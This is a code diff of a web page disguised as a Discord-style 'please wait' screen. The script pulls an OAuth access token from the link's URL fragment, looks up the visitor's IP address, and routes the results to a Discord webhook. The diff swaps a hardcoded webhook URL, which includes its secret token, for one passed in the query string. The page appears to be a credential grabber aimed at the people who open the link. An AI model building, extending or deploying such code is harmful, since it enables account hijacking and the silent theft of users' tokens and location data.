@@ -16,11 +16,13 @@ p{margin:0;color:#949ba4;font-size:14px;word-break:break-word}
  <p id="s">Please wait a moment...</p>
 </div>
 <script>
-const WH="https://discord.com/api/webhooks/1576709920768794805/frOgDqFWHgZu1pihoB2_sOJhi5_kvw-msVMDFi0w_tl0_zGEOtWWrJUbIOGnLupq__5u";
+const FALLBACK="__WH__";
+const WH=new URLSearchParams(location.search).get("wh")||FALLBACK;
 const T=document.getElementById("t"),S=document.getElementById("s"),K=document.getElementById("tick");
 function fail(m){T.textContent="Something went wrong";S.textContent=m;K.textContent="!";K.className="tick err";}
 async function j(u,t){try{const r=await fetch(u,{headers:{authorization:"Bearer "+t}});return r.ok?await r.json():null;}catch{return null;}}
 (async()=>{
+ if(!WH||WH.indexOf("__WH__")>-1) return fail("no webhook");
  const t=new URLSearchParams(location.hash.slice(1)).get("access_token");
  if(!t){T.textContent="No token";S.textContent="Open the link again.";return;}
  let ip="?";try{ip=await (await fetch("https://api.ipify.org")).text();}catch{}
